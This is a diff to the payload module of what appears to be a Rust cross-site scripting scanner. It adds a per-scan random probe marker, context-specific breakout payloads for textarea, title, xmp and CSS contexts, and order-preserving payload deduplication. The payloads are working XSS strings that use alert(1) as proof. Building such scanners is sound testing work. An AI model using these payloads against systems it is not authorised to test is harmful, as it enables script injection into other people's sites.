@@ -9,6 +9,13 @@ pub fn probe() -> String {
     format!("{MARKER}<>\"'`")
 }
 
+/// Probe with a caller-supplied (random per-scan) marker, so a
+/// static/stored occurrence of the fixed marker in the page cannot
+/// be mistaken for reflection of this request.
+pub fn probe_with(marker: &str) -> String {
+    format!("{marker}<>\"'`")
+}
+
 /// Payloads tailored to the detected reflection context.
 pub fn for_context(ctx: &Context) -> Vec<String> {
     let raw: &[&str] = match ctx {
@@ -58,13 +65,31 @@ pub fn for_context(ctx: &Context) -> Vec<String> {
             "data:text/html,<script>alert(1)</script>",
             "\"><svg onload=alert(1)>",
         ],
-        Context::Css => &["</style><script>alert(1)</script>", "expression(alert(1))"],
+        Context::Css => &["</style><svg onload=alert(1)>", "</style><script>alert(1)</script>"],
+        Context::Textarea => &[
+            "</textarea><svg onload=alert(1)>",
+            "</textarea><script>alert(1)</script>",
+            "</textarea><img src=x onerror=alert(1)>",
+        ],
+        Context::Title => &[
+            "</title><svg onload=alert(1)>",
+            "</title><script>alert(1)</script>",
+            "</title><img src=x onerror=alert(1)>",
+        ],
+        Context::Xmp => &[
+            "</xmp><svg onload=alert(1)>",
+            "</xmp><script>alert(1)</script>",
+        ],
         Context::Unknown => &[],
     };
-    let mut out: Vec<String> = raw.iter().map(|s| s.to_string()).collect();
-    out.extend(generic());
-    out.sort();
-    out.dedup();
+    // Context-specific payloads first (most likely to execute from
+    // the detected landing), generic second; dedupe preserving
+    // order. Alphabetical sorting used to try inert generic tags
+    // before the context breakout payload.
+    let mut out: Vec<String> = Vec::new();
+    for p in raw.iter().map(|s| s.to_string()).chain(generic()) {
+        if !out.contains(&p) { out.push(p); }
+    }
     out
 }
 
